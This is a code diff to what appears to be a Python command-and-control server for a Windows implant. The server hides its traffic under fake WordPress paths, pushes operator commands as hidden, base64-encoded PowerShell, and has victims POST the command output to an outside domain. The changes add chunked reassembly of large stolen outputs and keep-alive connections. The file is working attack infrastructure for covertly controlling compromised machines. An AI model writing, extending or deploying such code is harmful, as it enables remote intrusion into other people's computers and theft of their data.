@@ -195,6 +195,8 @@ BEACON_PATH = '/share/wp-content/files/'
 PIPES_PATH = '/share/wp-content/data'
 RESULTS_PATH = '///results'
 ALT_RESULTS_PATH = '/results'
+# Must match asm-pipes chunked POST flush threshold (full buffer before intermediate POST).
+RESULTS_CHUNK_BYTES = 4096
 UPLOAD_PATH = '/post/data/upload'
 INDEX_FILE = 'index.html'
 MODULES_DIR = 'modules'
@@ -336,6 +338,8 @@ class Session:
         self.pid = ''
         self.loaded_modules = set()
         self.cmd_capable = pipe_tag is not None
+        self.cmd_output_pending = ''
+        self.results_post_seq = 0
 
     def checkin(self):
         self.last_checkin = time.time()
@@ -766,7 +770,8 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                     shown_tag = _display_pipe_tag(session.pipe_tag)
                     if shown_tag != '-':
                         tag_text = f"[grey50]/{shown_tag}[/grey50]"
-                # print new session                        
+                # print new session
+                log("\n")                        
                 log(f"[red3]{logo.strip()}[/red3][grey58]   ┃   [/grey58][red3]{logo_2.strip()}  [/red3] [grey58]{session.display_id}{tag_text}: [/grey58][sky_blue2]{client_ip}[/sky_blue2] {label}")
                 log("\n")
                 if hasattr(C2Handler, '_pt_completer') and C2Handler._pt_completer:
@@ -810,12 +815,17 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                         log(f"[-] Task file not found: {task_file}")
 
                 if is_pipes and session.cmd_capable and session.cmd_queue:
+                    if session.cmd_output_pending:
+                        log("[yellow][!] Discarding incomplete multi-part command output (new command)[/yellow]")
+                    session.cmd_output_pending = ''
+                    session.results_post_seq = 0
                     cmd = session.cmd_queue.pop(0)
                     cmd_bytes = cmd.encode('utf-8')
                     log(f"[grey74][⊹] Executing: {escape(cmd)}[/grey74]")
                     self.send_response(200)
                     self.send_header('Content-type', 'text/plain')
                     self.send_header('Content-Length', len(cmd_bytes))
+                    self.send_header('Connection', 'keep-alive')
                     self.end_headers()
                     self.wfile.write(cmd_bytes)
                     return
@@ -904,8 +914,29 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 decoded = str(output) if output else ''
 
             client_ip = self.client_address[0]
+            is_structured = (
+                self.path.startswith('/share/wp-content/themes')
+                or self.path.startswith('/share/wp-content/plugins')
+                or self.path == '/share/wp-content/blog'
+                or self.path.startswith('/share/wp-content/blog/')
+                or self.path.startswith('/share/wp-content/sites/')
+            )
+            is_partial_chunk = False
+            post_seq = 0
             with SESSION_LOCK:
                 session, _ = _resolve_results_session(client_ip, result_tag)
+                if session:
+                    session.results_post_seq += 1
+                    post_seq = session.results_post_seq
+                if session and not is_structured:
+                    if decoded and len(decoded) >= RESULTS_CHUNK_BYTES:
+                        session.cmd_output_pending = (session.cmd_output_pending or '') + decoded
+                        is_partial_chunk = True
+                    else:
+                        pend = session.cmd_output_pending or ''
+                        if pend or decoded:
+                            decoded = pend + (decoded or '')
+                        session.cmd_output_pending = ''
             display = decoded if decoded else 'N/A'
             if self.path.startswith('/share/wp-content/themes'):
                 val = display.strip()
@@ -936,20 +967,38 @@ class C2Handler(http.server.SimpleHTTPRequestHandler):
                 if not session.cmd_capable:
                     session.cmd_capable = True
                     session.loaded_modules.add('pipes')
-                if decoded:
+                if decoded and not is_partial_chunk:
                     _apply_module_beacon_fields(session, self.path, decoded)
                     _parse_fingerprint(session, decoded)
-                w = console.width
-                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
+                if session and not is_structured and post_seq:
+                    if is_partial_chunk:
+                        log(
+                            f"[grey50][𝒊] results POST #{post_seq}: {content_length} B "
+                            f"(chunk, {len(session.cmd_output_pending)} B buffered)[/grey50]"
+                        )
+                    elif decoded:
+                        log(
+                            f"[grey50][𝒊] results POST #{post_seq}: {content_length} B "
+                            f"(final, {len(decoded)} B merged for OUT)[/grey50]"
+                        )
+                    else:
+                        log(
+                            f"[grey50][𝒊] results POST #{post_seq}: {content_length} B (empty body)[/grey50]"
+                        )
+                if not is_partial_chunk and decoded:
+                    w = console.width
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
                 _pending_ui_sync(session)
             else:
-                w = console.width
-                log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
+                if decoded:
+                    w = console.width
+                    log(f"\n[red3][♱] [/red3][grey58]OUT:[/grey58]\n[grey50]{'═'*w}[/grey50]\n{display}\n[grey50]{'═'*w}[/grey50]\n")
             
             try:
                 self.send_response(200)
                 self.send_header('Content-Type', 'text/plain')
                 self.send_header('Content-Length', '0')
+                self.send_header('Connection', 'keep-alive')
                 self.end_headers()
             except Exception:
                  pass
@@ -1524,14 +1573,14 @@ def command_input_thread():
             else:
                 if session.mode == 'raw':
                     session.cmd_queue.append(cmd)
-                    console.print(f"[𝒊] Queued: {cmd}", style="grey58")
+                    console.print(f"[𝒊] Queued: {escape(cmd)}", style="grey58")
                     _pending_ui_sync(session)
                 else:
                     raw_ps = f'[System.Net.ServicePointManager]::Expect100Continue = $false; $o=({cmd} *>&1 | Out-String); if ([string]::IsNullOrEmpty($o)) {{ $o = " " }}; $b=[System.Text.Encoding]::UTF8.GetBytes($o); iwr https://docs-share.org///results -UseBasicParsing -Method POST -Body $b'
                     encoded_cmd = base64.b64encode(raw_ps.encode('utf-16le')).decode('utf-8')
                     ps_cmd = f'powershell -nop -w hidden -enc {encoded_cmd}'
                     session.cmd_queue.append(ps_cmd)
-                    console.print(f"[𝒊] Queued: {cmd}", style="grey58")
+                    console.print(f"[𝒊] Queued: {escape(cmd)}", style="grey58")
                     _pending_ui_sync(session)
 
         except EOFError:
